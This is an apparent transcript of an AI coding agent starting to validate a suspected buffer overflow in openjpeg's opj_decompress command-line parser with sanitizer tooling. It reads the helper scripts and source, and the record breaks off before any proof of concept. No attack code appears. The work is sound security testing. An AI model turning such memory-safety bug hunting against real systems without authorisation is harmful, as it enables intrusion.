@@ -1,0 +1,3687 @@
+OpenAI Codex v0.136.0
+--------
+workdir: /home/kery-qi/yf/openjpeg
+model: gpt-5.5
+provider: popcornapi
+approval: never
+sandbox: danger-full-access
+reasoning effort: high
+reasoning summaries: none
+session id: 019e8e8b-86d5-7851-bf9e-4c78e2c10512
+--------
+user
+Use $sanitizer-vuln-validator for exactly one CSV-row vulnerability case.
+
+Repository: /home/kery-qi/yf/openjpeg
+Sanitizer binary: /home/kery-qi/yf/openjpeg/build/bin
+Output directory: /home/kery-qi/yf/openjpeg/row-validation-output/case-005
+CSV source: /home/kery-qi/yf/openjpeg/openjpeg.csv
+CSV row number: 5
+CSV row JSON: {"file": "src/bin/jp2/opj_decompress.c", "function": "parse_cmdline_decoder", "id": "case-005", "type": "Buffer Overflow"}
+Skill helper scripts: /home/kery-qi/.codex/skills/sanitizer-vuln-validator/scripts
+
+Suggested initialization command:
+
+```bash
+python3 /home/kery-qi/.codex/skills/sanitizer-vuln-validator/scripts/validate_case.py init \
+  --repo /home/kery-qi/yf/openjpeg \
+  --binary /home/kery-qi/yf/openjpeg/build/bin \
+  --record /home/kery-qi/yf/openjpeg/row-validation-output/case-005/row.json \
+  --out /home/kery-qi/yf/openjpeg/row-validation-output/case-005
+```
+
+Requirements:
+- Use $sanitizer-vuln-validator for exactly one case.
+- Do not process any other CSV rows.
+- Initialize the case workspace from the CSV row JSON.
+- Respect the validation mode constraint: library code may use a harness, but executable-contained code must be confirmed by running the sanitizer-built executable.
+- Write reports/case.md and summary.zh.md.
+- Run: check_completion.py --out OUTPUT --require-zh-report
+- Leave OUTPUT/result.json for the orchestrator.
+- In your final response, state the verdict and the result.json path.
+
+
+codex
+Using `sanitizer-vuln-validator` for this single CSV-row case. I’ll initialize `case-005`, inspect `parse_cmdline_decoder`, then validate through the sanitizer-built executable because this is jp2 CLI code.
+exec
+/bin/bash -lc 'ls -la /home/kery-qi/yf/openjpeg/build/bin && ls -la /home/kery-qi/yf/openjpeg/row-validation-output' in /home/kery-qi/yf/openjpeg
+exec
+/bin/bash -lc "sed -n '1,220p' /home/kery-qi/.codex/skills/sanitizer-vuln-validator/scripts/validate_case.py" in /home/kery-qi/yf/openjpeg
+ succeeded in 0ms:
+total 17848
+drwxrwxr-x 2 kery-qi kery-qi    4096 Jun  4 01:28 .
+drwxrwxr-x 7 kery-qi kery-qi    4096 Jun  4 01:27 ..
+lrwxrwxrwx 1 kery-qi kery-qi      15 Jun  4 01:28 libopenjp2.so -> libopenjp2.so.7
+-rwxrwxr-x 1 kery-qi kery-qi 8593256 Jun  4 01:28 libopenjp2.so.2.5.4
+lrwxrwxrwx 1 kery-qi kery-qi      19 Jun  4 01:28 libopenjp2.so.7 -> libopenjp2.so.2.5.4
+-rwxrwxr-x 1 kery-qi kery-qi 3307240 Jun  4 01:28 opj_compress
+-rwxrwxr-x 1 kery-qi kery-qi 3288696 Jun  4 01:28 opj_decompress
+-rwxrwxr-x 1 kery-qi kery-qi 3073464 Jun  4 01:28 opj_dump
+total 40
+drwxrwxr-x 10 kery-qi kery-qi 4096 Jun  4 01:32 .
+drwxrwxr-x 14 kery-qi kery-qi 4096 Jun  4 01:32 ..
+drwxrwxr-x  2 kery-qi kery-qi 4096 Jun  4 01:32 case-001
+drwxrwxr-x  2 kery-qi kery-qi 4096 Jun  4 01:32 case-002
+drwxrwxr-x 10 kery-qi kery-qi 4096 Jun  4 01:33 case-003
+drwxrwxr-x  2 kery-qi kery-qi 4096 Jun  4 01:32 case-004
+drwxrwxr-x  2 kery-qi kery-qi 4096 Jun  4 01:32 case-005
+drwxrwxr-x 10 kery-qi kery-qi 4096 Jun  4 01:33 case-006
+drwxrwxr-x 10 kery-qi kery-qi 4096 Jun  4 01:33 case-007
+drwxrwxr-x  2 kery-qi kery-qi 4096 Jun  4 01:32 case-008
+
+ succeeded in 0ms:
+#!/usr/bin/env python3
+"""Utilities for a single sanitizer vulnerability validation case."""
+
+from __future__ import annotations
+
+import argparse
+import csv
+import datetime as dt
+import hashlib
+import json
+import os
+import re
+import subprocess
+import sys
+from pathlib import Path
+from typing import Any
+
+
+SANITIZER_PATTERNS = [
+    ("ASan", re.compile(r"ERROR: AddressSanitizer: ([A-Za-z0-9_-]+)")),
+    ("ASan", re.compile(r"AddressSanitizer")),
+    ("UBSan", re.compile(r"runtime error: ([^\n]+)")),
+    ("MSan", re.compile(r"WARNING: MemorySanitizer: ([A-Za-z0-9_ -]+)")),
+    ("TSan", re.compile(r"WARNING: ThreadSanitizer: ([A-Za-z0-9_ -]+)")),
+    ("LSan", re.compile(r"ERROR: LeakSanitizer: ([A-Za-z0-9_ -]+)")),
+]
+
+DEFAULT_ENV = {
+    "ASAN_OPTIONS": "abort_on_error=1:symbolize=1:detect_leaks=0:allocator_may_return_null=1",
+    "UBSAN_OPTIONS": "halt_on_error=1:print_stacktrace=1",
+    "MSAN_OPTIONS": "halt_on_error=1:symbolize=1",
+    "TSAN_OPTIONS": "halt_on_error=1",
+    "LSAN_OPTIONS": "detect_leaks=0",
+}
+
+CASE_SUBDIRS = ["workspace", "build", "pocs", "inputs", "runs", "reports", "artifacts", "tmp"]
+
+
+def die(message: str) -> None:
+    print(f"error: {message}", file=sys.stderr)
+    raise SystemExit(2)
+
+
+def slug(value: str) -> str:
+    value = value.strip() or "case"
+    value = re.sub(r"[^A-Za-z0-9_.-]+", "-", value)
+    value = value.strip("-._")
+    return value[:120] or "case"
+
+
+def now_stamp() -> str:
+    return dt.datetime.now(dt.timezone.utc).strftime("%Y%m%dT%H%M%SZ")
+
+
+def sha256_file(path: Path | None) -> str | None:
+    if not path or not path.exists() or not path.is_file():
+        return None
+    h = hashlib.sha256()
+    with path.open("rb") as f:
+        for chunk in iter(lambda: f.read(1024 * 1024), b""):
+            h.update(chunk)
+    return h.hexdigest()
+
+
+def git_commit(repo: Path) -> str | None:
+    if not repo.exists():
+        return None
+    result = subprocess.run(
+        ["git", "-C", str(repo), "rev-parse", "HEAD"],
+        text=True,
+        stdout=subprocess.PIPE,
+        stderr=subprocess.DEVNULL,
+        timeout=5,
+        check=False,
+    )
+    return result.stdout.strip() if result.returncode == 0 else None
+
+
+def git_dirty(repo: Path) -> bool | None:
+    if not repo.exists():
+        return None
+    result = subprocess.run(
+        ["git", "-C", str(repo), "status", "--porcelain"],
+        text=True,
+        stdout=subprocess.PIPE,
+        stderr=subprocess.DEVNULL,
+        timeout=5,
+        check=False,
+    )
+    return bool(result.stdout.strip()) if result.returncode == 0 else None
+
+
+def normalize_case(record: dict[str, Any]) -> dict[str, Any]:
+    item = dict(record)
+    item["id"] = slug(str(item.get("id") or item.get("record_id") or "case"))
+    item.setdefault("file", "")
+    item.setdefault("function", "")
+    item.setdefault("type", item.get("vulnerability_type", ""))
+    return item
+
+
+def read_record_file(path: Path) -> dict[str, Any]:
+    suffix = path.suffix.lower()
+    records: list[dict[str, Any]]
+
+    if suffix in {".jsonl", ".ndjson"}:
+        records = []
+        with path.open("r", encoding="utf-8") as f:
+            for line_no, line in enumerate(f, 1):
+                line = line.strip()
+                if not line:
+                    continue
+                try:
+                    data = json.loads(line)
+                except json.JSONDecodeError as exc:
+                    die(f"{path}:{line_no}: invalid JSONL: {exc}")
+                if not isinstance(data, dict):
+                    die(f"{path}:{line_no}: each JSONL row must be an object")
+                records.append(data)
+    elif suffix == ".json":
+        try:
+            data = json.loads(path.read_text(encoding="utf-8"))
+        except json.JSONDecodeError as exc:
+            die(f"{path}: invalid JSON: {exc}")
+        if isinstance(data, dict) and isinstance(data.get("records"), list):
+            data = data["records"]
+        elif isinstance(data, dict):
+            data = [data]
+        if not isinstance(data, list) or not all(isinstance(item, dict) for item in data):
+            die("JSON case file must be one object, one-object list, or object with one records entry")
+        records = data
+    elif suffix == ".csv":
+        with path.open("r", encoding="utf-8", newline="") as f:
+            records = list(csv.DictReader(f))
+    elif suffix in {".yaml", ".yml"}:
+        try:
+            import yaml  # type: ignore
+        except ImportError:
+            die("YAML input requires PyYAML; convert the case to JSON/JSONL/CSV or install PyYAML")
+        data = yaml.safe_load(path.read_text(encoding="utf-8"))
+        if isinstance(data, dict) and isinstance(data.get("records"), list):
+            data = data["records"]
+        elif isinstance(data, dict):
+            data = [data]
+        if not isinstance(data, list) or not all(isinstance(item, dict) for item in data):
+            die("YAML case file must be one object, one-object list, or object with one records entry")
+        records = data
+    else:
+        die(f"unsupported record format: {path.suffix}; use JSON, JSONL, CSV, or YAML")
+
+    if len(records) != 1:
+        die(f"single-case mode requires exactly one record; found {len(records)} in {path}")
+    return normalize_case(records[0])
+
+
+def read_record_json(value: str) -> dict[str, Any]:
+    try:
+        data = json.loads(value)
+    except json.JSONDecodeError as exc:
+        die(f"--record-json is not valid JSON: {exc}")
+    if isinstance(data, dict) and isinstance(data.get("records"), list):
+        records = data["records"]
+        if len(records) != 1 or not isinstance(records[0], dict):
+            die("--record-json records must contain exactly one object")
+        data = records[0]
+    if not isinstance(data, dict):
+        die("--record-json must be a JSON object")
+    return normalize_case(data)
+
+
+def case_from_args(args: argparse.Namespace) -> dict[str, Any]:
+    if args.record_json:
+        record = read_record_json(args.record_json)
+    elif args.record:
+        record = read_record_file(Path(args.record).resolve())
+    else:
+        missing = [name for name in ["id", "file", "function", "type"] if not getattr(args, name)]
+        if missing:
+            die("missing required case fields without --record: " + ", ".join(f"--{name}" for name in missing))
+        record = {
+            "id": args.id,
+            "file": args.file,
+            "function": args.function,
+            "type": args.type,
+        }
+
+    for key in ["id", "file", "function", "type", "description", "notes", "sanitizer", "entrypoint", "input_format"]:
+        value = getattr(args, key, None)
+        if value:
+            record[key] = value
+    for field in args.field or []:
+        if "=" not in field:
+            die(f"--field expects key=value, got: {field}")
+        key, value = field.split("=", 1)
+        record[key.strip()] = value
+    return normalize_case(record)
+
+
+def ensure_layout(out: Path) -> None:
+    for subdir in CASE_SUBDIRS:
+        (out / subdir).mkdir(parents=True, exist_ok=True)
+
+
+def write_json(path: Path, data: Any) -> None:
+    path.parent.mkdir(parents=True, exist_ok=True)
+    path.write_text(json.dumps(data, indent=2, sort_keys=True) + "\n", encoding="utf-8")
+
+
+def load_json(path: Path) -> Any:
+    if not path.exists():
+        die(f"missing file: {path}")
+    return json.loads(path.read_text(encoding="utf-8"))
+
+
+def load_case(out: Path) -> dict[str, Any]:
+    return load_json(out / "case.json")
+
+
+def report_template(record: dict[str, Any], manifest: dict[str, Any], out: Path) -> str:
+    rid = record["id"]
+
+exec
+/bin/bash -lc 'pwd && git rev-parse HEAD && git status --short' in /home/kery-qi/yf/openjpeg
+ succeeded in 0ms:
+/home/kery-qi/yf/openjpeg
+6c4a29b00211eb0430fa0e5e890f1ce5c80f409f
+?? build/
+?? openjpeg.csv
+?? row-validation-output/
+
+codex
+The repo is at commit `6c4a29b...`; `build/bin` contains the ASan-capable CLI executables and `case-005` already exists as an output directory. I’m going to add the one-row JSON record there and run the skill initializer against only that record.
+exec
+/bin/bash -lc "sed -n '250,620p' src/bin/jp2/opj_decompress.c" in /home/kery-qi/yf/openjpeg
+ succeeded in 0ms:
+    }
+    fprintf(stdout, "  -allow-partial\n"
+            "    Disable strict mode to allow decoding partial codestreams.\n");
+    fprintf(stdout, "  -quiet\n"
+            "    Disable output from the library and other output.\n");
+    /* UniPG>> */
+#ifdef USE_JPWL
+    fprintf(stdout, "  -W <options>\n"
+            "    Activates the JPWL correction capability, if the codestream complies.\n"
+            "    Options can be a comma separated list of <param=val> tokens:\n"
+            "    c, c=numcomps\n"
+            "       numcomps is the number of expected components in the codestream\n"
+            "       (search of first EPB rely upon this, default is %d)\n",
+            JPWL_EXPECTED_COMPONENTS);
+#endif /* USE_JPWL */
+    /* <<UniPG */
+    fprintf(stdout, "\n");
+}
+
+/* -------------------------------------------------------------------------- */
+
+static OPJ_BOOL parse_precision(const char* option,
+                                opj_decompress_parameters* parameters)
+{
+    const char* l_remaining = option;
+    OPJ_BOOL l_result = OPJ_TRUE;
+
+    /* reset */
+    if (parameters->precision) {
+        free(parameters->precision);
+        parameters->precision = NULL;
+    }
+    parameters->nb_precision = 0U;
+
+    for (;;) {
+        int prec;
+        char mode;
+        char comma;
+        int count;
+
+        count = sscanf(l_remaining, "%d%c%c", &prec, &mode, &comma);
+        if (count == 1) {
+            mode = 'C';
+            count++;
+        }
+        if ((count == 2) || (mode == ',')) {
+            if (mode == ',') {
+                mode = 'C';
+            }
+            comma = ',';
+            count = 3;
+        }
+        if (count == 3) {
+            if ((prec < 1) || (prec > 32)) {
+                fprintf(stderr, "Invalid precision %d in precision option %s\n", prec, option);
+                l_result = OPJ_FALSE;
+                break;
+            }
+            if ((mode != 'C') && (mode != 'S')) {
+                fprintf(stderr, "Invalid precision mode %c in precision option %s\n", mode,
+                        option);
+                l_result = OPJ_FALSE;
+                break;
+            }
+            if (comma != ',') {
+                fprintf(stderr, "Invalid character %c in precision option %s\n", comma, option);
+                l_result = OPJ_FALSE;
+                break;
+            }
+
+            if (parameters->precision == NULL) {
+                /* first one */
+                parameters->precision = (opj_precision *)malloc(sizeof(opj_precision));
+                if (parameters->precision == NULL) {
+                    fprintf(stderr, "Could not allocate memory for precision option\n");
+                    l_result = OPJ_FALSE;
+                    break;
+                }
+            } else {
+                OPJ_UINT32 l_new_size = parameters->nb_precision + 1U;
+                opj_precision* l_new;
+
+                if (l_new_size == 0U) {
+                    fprintf(stderr, "Could not allocate memory for precision option\n");
+                    l_result = OPJ_FALSE;
+                    break;
+                }
+
+                l_new = (opj_precision *)realloc(parameters->precision,
+                                                 l_new_size * sizeof(opj_precision));
+                if (l_new == NULL) {
+                    fprintf(stderr, "Could not allocate memory for precision option\n");
+                    l_result = OPJ_FALSE;
+                    break;
+                }
+                parameters->precision = l_new;
+            }
+
+            parameters->precision[parameters->nb_precision].prec = (OPJ_UINT32)prec;
+            switch (mode) {
+            case 'C':
+                parameters->precision[parameters->nb_precision].mode = OPJ_PREC_MODE_CLIP;
+                break;
+            case 'S':
+                parameters->precision[parameters->nb_precision].mode = OPJ_PREC_MODE_SCALE;
+                break;
+            default:
+                break;
+            }
+            parameters->nb_precision++;
+
+            l_remaining = strchr(l_remaining, ',');
+            if (l_remaining == NULL) {
+                break;
+            }
+            l_remaining += 1;
+        } else {
+            fprintf(stderr, "Could not parse precision option %s\n", option);
+            l_result = OPJ_FALSE;
+            break;
+        }
+    }
+
+    return l_result;
+}
+
+/* -------------------------------------------------------------------------- */
+
+unsigned int get_num_images(char *imgdirpath)
+{
+    DIR *dir;
+    struct dirent* content;
+    unsigned int num_images = 0;
+
+    /*Reading the input images from given input directory*/
+
+    dir = opendir(imgdirpath);
+    if (!dir) {
+        fprintf(stderr, "Could not open Folder %s\n", imgdirpath);
+        return 0;
+    }
+
+    while ((content = readdir(dir)) != NULL) {
+        if (strcmp(".", content->d_name) == 0 || strcmp("..", content->d_name) == 0) {
+            continue;
+        }
+        if (num_images == UINT_MAX) {
+            fprintf(stderr, "Too many files in folder %s\n", imgdirpath);
+            num_images = 0;
+            break;
+        }
+        num_images++;
+
+    }
+    closedir(dir);
+    return num_images;
+}
+
+/* -------------------------------------------------------------------------- */
+int load_images(dircnt_t *dirptr, char *imgdirpath)
+{
+    DIR *dir;
+    struct dirent* content;
+    int i = 0;
+
+    /*Reading the input images from given input directory*/
+
+    dir = opendir(imgdirpath);
+    if (!dir) {
+        fprintf(stderr, "Could not open Folder %s\n", imgdirpath);
+        return 1;
+    } else   {
+        fprintf(stderr, "Folder opened successfully\n");
+    }
+
+    while ((content = readdir(dir)) != NULL) {
+        if (strcmp(".", content->d_name) == 0 || strcmp("..", content->d_name) == 0) {
+            continue;
+        }
+
+        strcpy(dirptr->filename[i], content->d_name);
+        i++;
+    }
+    closedir(dir);
+    return 0;
+}
+
+/* -------------------------------------------------------------------------- */
+int get_file_format(const char *filename)
+{
+    unsigned int i;
+    static const char * const extension[] = {
+        "pgx", "pnm", "pgm", "ppm", "bmp",
+        "tif", "tiff",
+        "raw", "yuv", "rawl",
+        "tga", "png",
+        "j2k", "jp2", "jpt", "j2c", "jpc",
+        "jph", /* HTJ2K with JP2 boxes */
+        "jhc" /* HTJ2K codestream */
+    };
+    static const int format[] = {
+        PGX_DFMT, PXM_DFMT, PXM_DFMT, PXM_DFMT, BMP_DFMT,
+        TIF_DFMT, TIF_DFMT,
+        RAW_DFMT, RAW_DFMT, RAWL_DFMT,
+        TGA_DFMT, PNG_DFMT,
+        J2K_CFMT, JP2_CFMT, JPT_CFMT, J2K_CFMT, J2K_CFMT,
+        JP2_CFMT, /* HTJ2K with JP2 boxes */
+        J2K_CFMT /* HTJ2K codestream */
+    };
+    const char * ext = strrchr(filename, '.');
+    if (ext == NULL) {
+        return -1;
+    }
+    ext++;
+    if (*ext) {
+        for (i = 0; i < sizeof(format) / sizeof(*format); i++) {
+            if (strcasecmp(ext, extension[i]) == 0) {
+                return format[i];
+            }
+        }
+    }
+
+    return -1;
+}
+
+#ifdef _WIN32
+const char* path_separator = "\\";
+#else
+const char* path_separator = "/";
+#endif
+
+/* -------------------------------------------------------------------------- */
+char get_next_file(unsigned int imageno, dircnt_t *dirptr, img_fol_t *img_fol,
+                   opj_decompress_parameters *parameters)
+{
+    char image_filename[OPJ_PATH_LEN], infilename[OPJ_PATH_LEN],
+         outfilename[OPJ_PATH_LEN], temp_ofname[OPJ_PATH_LEN];
+    char *temp_p, temp1[OPJ_PATH_LEN] = "";
+
+    strcpy(image_filename, dirptr->filename[imageno]);
+    fprintf(stderr, "File Number %u \"%s\"\n", imageno, image_filename);
+    if (strlen(img_fol->imgdirpath) + strlen(path_separator) + strlen(
+                image_filename) + 1 > sizeof(infilename)) {
+        return 1;
+    }
+    strcpy(infilename, img_fol->imgdirpath);
+    strcat(infilename, path_separator);
+    strcat(infilename, image_filename);
+    parameters->decod_format = infile_format(infilename);
+    if (parameters->decod_format == -1) {
+        return 1;
+    }
+    if (opj_strcpy_s(parameters->infile, sizeof(parameters->infile),
+                     infilename) != 0) {
+        return 1;
+    }
+
+    /*Set output file*/
+    strcpy(temp_ofname, strtok(image_filename, "."));
+    while ((temp_p = strtok(NULL, ".")) != NULL) {
+        strcat(temp_ofname, temp1);
+        sprintf(temp1, ".%s", temp_p);
+    }
+    if (img_fol->set_out_format == 1) {
+        if (strlen(img_fol->imgdirpath) + 1 + strlen(temp_ofname) + 1 + strlen(
+                    img_fol->out_format) + 1 > sizeof(outfilename)) {
+            return 1;
+        }
+        strcpy(outfilename, img_fol->imgdirpath);
+        strcat(outfilename, "/");
+        strcat(outfilename, temp_ofname);
+        strcat(outfilename, ".");
+        strcat(outfilename, img_fol->out_format);
+        if (opj_strcpy_s(parameters->outfile, sizeof(parameters->outfile),
+                         outfilename) != 0) {
+            return 1;
+        }
+    }
+    return 0;
+}
+
+/* -------------------------------------------------------------------------- */
+#define JP2_RFC3745_MAGIC "\x00\x00\x00\x0c\x6a\x50\x20\x20\x0d\x0a\x87\x0a"
+#define JP2_MAGIC "\x0d\x0a\x87\x0a"
+/* position 45: "\xff\x52" */
+#define J2K_CODESTREAM_MAGIC "\xff\x4f\xff\x51"
+
+static int infile_format(const char *fname)
+{
+    FILE *reader;
+    const char *s, *magic_s;
+    int ext_format, magic_format;
+    unsigned char buf[12];
+    OPJ_SIZE_T l_nb_read;
+
+    reader = fopen(fname, "rb");
+
+    if (reader == NULL) {
+        return -2;
+    }
+
+    memset(buf, 0, 12);
+    l_nb_read = fread(buf, 1, 12, reader);
+    fclose(reader);
+    if (l_nb_read != 12) {
+        return -1;
+    }
+
+
+
+    ext_format = get_file_format(fname);
+
+    if (ext_format == JPT_CFMT) {
+        return JPT_CFMT;
+    }
+
+    if (memcmp(buf, JP2_RFC3745_MAGIC, 12) == 0 || memcmp(buf, JP2_MAGIC, 4) == 0) {
+        magic_format = JP2_CFMT;
+        magic_s = ".jp2 or .jph";
+    } else if (memcmp(buf, J2K_CODESTREAM_MAGIC, 4) == 0) {
+        magic_format = J2K_CFMT;
+        magic_s = ".j2k or .jpc or .j2c or .jhc";
+    } else {
+        return -1;
+    }
+
+    if (magic_format == ext_format) {
+        return ext_format;
+    }
+
+    s = fname + strlen(fname) - 4;
+
+    fputs("\n===========================================\n", stderr);
+    fprintf(stderr, "The extension of this file is incorrect.\n"
+            "FOUND %s. SHOULD BE %s\n", s, magic_s);
+    fputs("===========================================\n", stderr);
+
+    return magic_format;
+}
+
+/* -------------------------------------------------------------------------- */
+/**
+ * Parse the command line
+ */
+/* -------------------------------------------------------------------------- */
+int parse_cmdline_decoder(int argc, char **argv,
+                          opj_decompress_parameters *parameters, img_fol_t *img_fol)
+{
+    /* parse the command line */
+    int totlen, c;
+    opj_option_t long_option[] = {
+        {"ImgDir",    REQ_ARG, NULL, 'y'},
+        {"OutFor",    REQ_ARG, NULL, 'O'},
+        {"force-rgb", NO_ARG,  NULL, 1},
+        {"upsample",  NO_ARG,  NULL, 1},
+        {"split-pnm", NO_ARG,  NULL, 1},
+        {"threads",   REQ_ARG, NULL, 'T'},
+        {"quiet", NO_ARG,  NULL, 1},
+        {"allow-partial", NO_ARG,  NULL, 1},
+    };
+
+    const char optlist[] = "i:o:r:l:x:d:t:p:c:"
+
+                           /* UniPG>> */
+#ifdef USE_JPWL
+                           "W:"
+#endif /* USE_JPWL */
+                           /* <<UniPG */
+                           "h"     ;
+
+    long_option[2].flag = &(parameters->force_rgb);
+
+exec
+/bin/bash -lc 'rg -n "parse_cmdline_decoder|outfile|infile|opj_decompress" src/bin/jp2/opj_decompress.c CMakeLists.txt src/bin/jp2/CMakeLists.txt' in /home/kery-qi/yf/openjpeg
+ succeeded in 0ms:
+src/bin/jp2/CMakeLists.txt:45:foreach(exe opj_decompress opj_compress opj_dump)
+src/bin/jp2/CMakeLists.txt:82:              ${OPENJPEG_SOURCE_DIR}/doc/man/man1/opj_decompress.1
+src/bin/jp2/opj_decompress.c:112:typedef struct opj_decompress_params {
+src/bin/jp2/opj_decompress.c:117:    char infile[OPJ_PATH_LEN];
+src/bin/jp2/opj_decompress.c:119:    char outfile[OPJ_PATH_LEN];
+src/bin/jp2/opj_decompress.c:162:} opj_decompress_parameters;
+src/bin/jp2/opj_decompress.c:170:                   opj_decompress_parameters *parameters);
+src/bin/jp2/opj_decompress.c:171:static int infile_format(const char *fname);
+src/bin/jp2/opj_decompress.c:173:int parse_cmdline_decoder(int argc, char **argv,
+src/bin/jp2/opj_decompress.c:174:                          opj_decompress_parameters *parameters, img_fol_t *img_fol);
+src/bin/jp2/opj_decompress.c:184:            "\nThis is the opj_decompress utility from the OpenJPEG project.\n"
+src/bin/jp2/opj_decompress.c:272:                                opj_decompress_parameters* parameters)
+src/bin/jp2/opj_decompress.c:483:                   opj_decompress_parameters *parameters)
+src/bin/jp2/opj_decompress.c:485:    char image_filename[OPJ_PATH_LEN], infilename[OPJ_PATH_LEN],
+src/bin/jp2/opj_decompress.c:486:         outfilename[OPJ_PATH_LEN], temp_ofname[OPJ_PATH_LEN];
+src/bin/jp2/opj_decompress.c:492:                image_filename) + 1 > sizeof(infilename)) {
+src/bin/jp2/opj_decompress.c:495:    strcpy(infilename, img_fol->imgdirpath);
+src/bin/jp2/opj_decompress.c:496:    strcat(infilename, path_separator);
+src/bin/jp2/opj_decompress.c:497:    strcat(infilename, image_filename);
+src/bin/jp2/opj_decompress.c:498:    parameters->decod_format = infile_format(infilename);
+src/bin/jp2/opj_decompress.c:502:    if (opj_strcpy_s(parameters->infile, sizeof(parameters->infile),
+src/bin/jp2/opj_decompress.c:503:                     infilename) != 0) {
+src/bin/jp2/opj_decompress.c:515:                    img_fol->out_format) + 1 > sizeof(outfilename)) {
+src/bin/jp2/opj_decompress.c:518:        strcpy(outfilename, img_fol->imgdirpath);
+src/bin/jp2/opj_decompress.c:519:        strcat(outfilename, "/");
+src/bin/jp2/opj_decompress.c:520:        strcat(outfilename, temp_ofname);
+src/bin/jp2/opj_decompress.c:521:        strcat(outfilename, ".");
+src/bin/jp2/opj_decompress.c:522:        strcat(outfilename, img_fol->out_format);
+src/bin/jp2/opj_decompress.c:523:        if (opj_strcpy_s(parameters->outfile, sizeof(parameters->outfile),
+src/bin/jp2/opj_decompress.c:524:                         outfilename) != 0) {
+src/bin/jp2/opj_decompress.c:537:static int infile_format(const char *fname)
+src/bin/jp2/opj_decompress.c:595:int parse_cmdline_decoder(int argc, char **argv,
+src/bin/jp2/opj_decompress.c:596:                          opj_decompress_parameters *parameters, img_fol_t *img_fol)
+src/bin/jp2/opj_decompress.c:637:            char *infile = opj_optarg;
+src/bin/jp2/opj_decompress.c:638:            parameters->decod_format = infile_format(infile);
+src/bin/jp2/opj_decompress.c:648:                        "!! infile cannot be read: %s !!\n\n",
+src/bin/jp2/opj_decompress.c:649:                        infile);
+src/bin/jp2/opj_decompress.c:655:                        infile);
+src/bin/jp2/opj_decompress.c:658:            if (opj_strcpy_s(parameters->infile, sizeof(parameters->infile), infile) != 0) {
+src/bin/jp2/opj_decompress.c:668:            char *outfile = opj_optarg;
+src/bin/jp2/opj_decompress.c:669:            parameters->cod_format = get_file_format(outfile);
+src/bin/jp2/opj_decompress.c:683:                        outfile);
+src/bin/jp2/opj_decompress.c:686:            if (opj_strcpy_s(parameters->outfile, sizeof(parameters->outfile),
+src/bin/jp2/opj_decompress.c:687:                             outfile) != 0) {
+src/bin/jp2/opj_decompress.c:932:        if (!(parameters->infile[0] == 0)) {
+src/bin/jp2/opj_decompress.c:943:        if (!((parameters->outfile[0] == 0))) {
+src/bin/jp2/opj_decompress.c:948:        if ((parameters->infile[0] == 0) || (parameters->outfile[0] == 0)) {
+src/bin/jp2/opj_decompress.c:1058:static void set_default_parameters(opj_decompress_parameters* parameters)
+src/bin/jp2/opj_decompress.c:1061:        memset(parameters, 0, sizeof(opj_decompress_parameters));
+src/bin/jp2/opj_decompress.c:1072:static void destroy_parameters(opj_decompress_parameters* parameters)
+src/bin/jp2/opj_decompress.c:1097:                "ERROR -> opj_decompress: failed to allocate memory for RGB image!\n");
+src/bin/jp2/opj_decompress.c:1135:                "ERROR -> opj_decompress: failed to allocate memory for RGB image!\n");
+src/bin/jp2/opj_decompress.c:1183:                    "ERROR -> opj_decompress: -upsample not supported with reduction\n");
+src/bin/jp2/opj_decompress.c:1200:                "ERROR -> opj_decompress: failed to allocate memory for upsampled components!\n");
+src/bin/jp2/opj_decompress.c:1234:                "ERROR -> opj_decompress: failed to allocate memory for upsampled components!\n");
+src/bin/jp2/opj_decompress.c:1263:                        "ERROR -> opj_decompress: Invalid image/component parameters found when upsampling\n");
+src/bin/jp2/opj_decompress.c:1348:    opj_decompress_parameters parameters;           /* decompression parameters */
+src/bin/jp2/opj_decompress.c:1365:    if (parse_cmdline_decoder(argc, argv, &parameters, &img_fol) == 1) {
+src/bin/jp2/opj_decompress.c:1442:        l_stream = opj_stream_create_default_file_stream(parameters.infile, 1);
+src/bin/jp2/opj_decompress.c:1445:                    parameters.infile);
+src/bin/jp2/opj_decompress.c:1493:            fprintf(stderr, "ERROR -> opj_decompress: failed to setup the decoder\n");
+src/bin/jp2/opj_decompress.c:1503:            fprintf(stderr, "ERROR -> opj_decompress: failed to disable strict mode\n");
+src/bin/jp2/opj_decompress.c:1512:            fprintf(stderr, "ERROR -> opj_decompress: failed to set number of threads\n");
+src/bin/jp2/opj_decompress.c:1521:            fprintf(stderr, "ERROR -> opj_decompress: failed to read the header\n");
+src/bin/jp2/opj_decompress.c:1535:                        "ERROR -> opj_decompress: failed to set the component indices!\n");
+src/bin/jp2/opj_decompress.c:1550:                        "ERROR -> opj_decompress: failed to set the resolution factor tile!\n");
+src/bin/jp2/opj_decompress.c:1573:                fprintf(stderr, "ERROR -> opj_decompress: failed to set the decoded area\n");
+src/bin/jp2/opj_decompress.c:1584:                fprintf(stderr, "ERROR -> opj_decompress: failed to decode image!\n");
+src/bin/jp2/opj_decompress.c:1602:                fprintf(stderr, "ERROR -> opj_decompress: failed to decode tile!\n");
+src/bin/jp2/opj_decompress.c:1687:                        "ERROR -> opj_decompress: failed to upsample image components!\n");
+src/bin/jp2/opj_decompress.c:1705:                        "ERROR -> opj_decompress: don't know how to convert image to RGB colorspace!\n");
+src/bin/jp2/opj_decompress.c:1711:                fprintf(stderr, "ERROR -> opj_decompress: failed to convert to RGB image!\n");
+src/bin/jp2/opj_decompress.c:1722:            if (imagetopnm(image, parameters.outfile, parameters.split_pnm)) {
+src/bin/jp2/opj_decompress.c:1723:                fprintf(stderr, "[ERROR] Outfile %s not generated\n", parameters.outfile);
+src/bin/jp2/opj_decompress.c:1726:                fprintf(stdout, "[INFO] Generated Outfile %s\n", parameters.outfile);
+src/bin/jp2/opj_decompress.c:1731:            if (imagetopgx(image, parameters.outfile)) {
+src/bin/jp2/opj_decompress.c:1732:                fprintf(stderr, "[ERROR] Outfile %s not generated\n", parameters.outfile);
+src/bin/jp2/opj_decompress.c:1735:                fprintf(stdout, "[INFO] Generated Outfile %s\n", parameters.outfile);
+src/bin/jp2/opj_decompress.c:1740:            if (imagetobmp(image, parameters.outfile)) {
+src/bin/jp2/opj_decompress.c:1741:                fprintf(stderr, "[ERROR] Outfile %s not generated\n", parameters.outfile);
+src/bin/jp2/opj_decompress.c:1744:                fprintf(stdout, "[INFO] Generated Outfile %s\n", parameters.outfile);
+src/bin/jp2/opj_decompress.c:1749:            if (imagetotif(image, parameters.outfile)) {
+src/bin/jp2/opj_decompress.c:1750:                fprintf(stderr, "[ERROR] Outfile %s not generated\n", parameters.outfile);
+src/bin/jp2/opj_decompress.c:1753:                fprintf(stdout, "[INFO] Generated Outfile %s\n", parameters.outfile);
+src/bin/jp2/opj_decompress.c:1758:            if (imagetoraw(image, parameters.outfile)) {
